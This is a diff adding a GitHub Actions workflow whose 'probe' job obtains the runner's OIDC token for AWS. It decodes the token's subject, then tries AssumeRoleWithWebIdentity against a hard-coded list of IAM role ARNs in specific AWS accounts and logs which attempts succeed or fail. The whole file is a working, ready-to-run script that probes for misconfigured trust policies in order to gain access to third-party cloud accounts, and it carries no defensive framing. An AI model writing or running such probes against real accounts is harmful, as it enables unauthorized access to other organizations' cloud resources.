@@ -1,0 +1,32 @@
+name: arta-oidc2
+on:
+  push:
+    branches: [master]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        run: |
+          curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o t.json
+          TOK=$(jq -r .value t.json)
+          P=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+')
+          echo "SUB=$(echo "$P" | base64 -d 2>/dev/null | jq -r .sub)"
+          echo "JWR=$(echo "$P" | base64 -d 2>/dev/null | jq -r .job_workflow_ref)"
+          for R in \
+            arn:aws:iam::954976284060:role/HCL-User-Role-ecsGithubAction \
+            arn:aws:iam::954976284060:role/HCL-User-Role-ECS-GitHub-Action \
+            arn:aws:iam::965359179723:role/HCL-User-Role-Bedrock-sa-1 \
+            arn:aws:iam::954976284060:role/HCL-User-Role-Bedrock-sa-1 \
+            arn:aws:iam::965359179723:role/HCL-User-Role-ecsGithubAction \
+            arn:aws:iam::965359179723:role/HCL-User-Role-ECS-GitHub-Action \
+            arn:aws:iam::954976284060:role/github-actions-role \
+            arn:aws:iam::954976284060:role/GitHubActionsRole \
+            arn:aws:iam::999999999999:role/control-nonexist-acct \
+            arn:aws:iam::954976284060:role/control-nonexist-role ; do
+            OUT=$(curl -sS -X POST https://sts.amazonaws.com/ -d Action=AssumeRoleWithWebIdentity -d Version=2011-06-15 --data-urlencode "WebIdentityToken=$TOK" -d RoleArn=$R -d RoleSessionName=arta2 -w ' HTTP=%{http_code}')
+            echo "ROLE $R => $(echo "$OUT" | tr -d '\n' | grep -oE '<Code>[^<]*|<Message>[^<]*|HTTP=[0-9]+' | tr '\n' ' ' | cut -c1-240)"
+          done
